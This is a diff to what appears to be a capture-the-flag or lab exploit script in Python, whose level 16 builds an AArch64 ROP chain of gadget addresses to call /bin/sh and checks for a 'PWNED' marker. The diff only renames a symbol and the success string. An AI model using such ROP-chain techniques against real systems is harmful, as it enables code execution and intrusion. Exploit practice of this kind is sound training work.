@@ -19,7 +19,7 @@ def run_level16() -> bool:
     chain[16:24] = p64(elf.symbols["binsh"])            # outer が x29+16 を puts する
     chain[32:40] = p64(elf.symbols["binsh"])            # x0（sp は +32 から始まる）
     chain[40:48] = p64(elf.symbols["gadget_set_x1"])
-    chain[48:56] = p64(elf.symbols["argv_rop"])
+    chain[48:56] = p64(elf.symbols["argv_lv16"])
     chain[56:64] = p64(elf.symbols["gadget_set_x2"])
     chain[64:72] = p64(0)
     chain[72:80] = p64(elf.symbols["gadget_set_x8"])
@@ -32,7 +32,7 @@ def run_level16() -> bool:
     io.shutdown("send")
     out = io.recvall(timeout=5).decode(errors="replace")
     print(out[-200:])
-    return "PWNED_ROP_AARCH64" in out
+    return "PWNED_ROP_AARCH64_LV16" in out
 
 
 def run() -> bool:
